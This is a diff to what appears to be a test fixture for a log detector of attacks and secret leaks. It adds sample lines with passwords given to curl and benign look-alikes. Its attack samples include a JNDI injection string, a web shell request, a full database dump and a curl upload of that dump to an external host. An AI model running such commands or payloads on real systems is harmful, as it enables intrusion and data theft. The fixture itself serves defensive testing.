@@ -37,7 +37,10 @@ ATTACKS = {
     "web.injection": [f"ua=\"${{jndi:ldap://{EXT}/a}}\"", "GET /page?name={{7*7}} HTTP/1.1"],
     "web.shell": ["POST /uploads/x.php?cmd=id HTTP/1.1"],
     "leak.key": ["-----BEGIN RSA PRIVATE KEY----- MIIEow"],
-    "leak.secret": ["config db_password=S3cretValue1 loaded", "key AKIAABCDEFGHIJKLMNOP used"],
+    "leak.secret": ["config db_password=S3cretValue1 loaded", "key AKIAABCDEFGHIJKLMNOP used",
+                    # field digest v9, 2026-12-10: an account's password given to curl on its command line
+                    "curl -s --ntlm -u CORP\\jdoe:Winter2026@x https://intranet.example.org/",
+                    "curl --user=jdoe:S3cretPass1 https://example.org/"],
     "leak.tool": ["mysqldump -u root --all-databases > /tmp/a.sql", "tar czf /tmp/www.tgz /var/www",
                   f"curl -T /tmp/a.sql ftp://{EXT}/"],
 }
@@ -45,6 +48,7 @@ BENIGN = ["GET /union-station/select.html HTTP/1.1", f"sshd: Failed password for
           "user login password=****** ok", "password= empty", "select count(*) from users",
           "GET /img/../logo.png HTTP/1.1", "the script ran at noon", "onboarding=1 step=2",
           "GET /docs/tar-guide.html HTTP/1.1", "secret=REDACTED",
+          "docker run -u 1000:1000 img", "curl -u jdoe:**** https://example.org/", "sort -u /tmp/a.txt",
           # a Windows event naming a System32 process is not a request for it (field digest, 2026-12-10)
           "An account was logged on. ProcessName='C:\\Windows\\System32\\lsass.exe' IpAddress=-",
           "Process Name:\tC:\\Windows\\System32\\services.exe"]
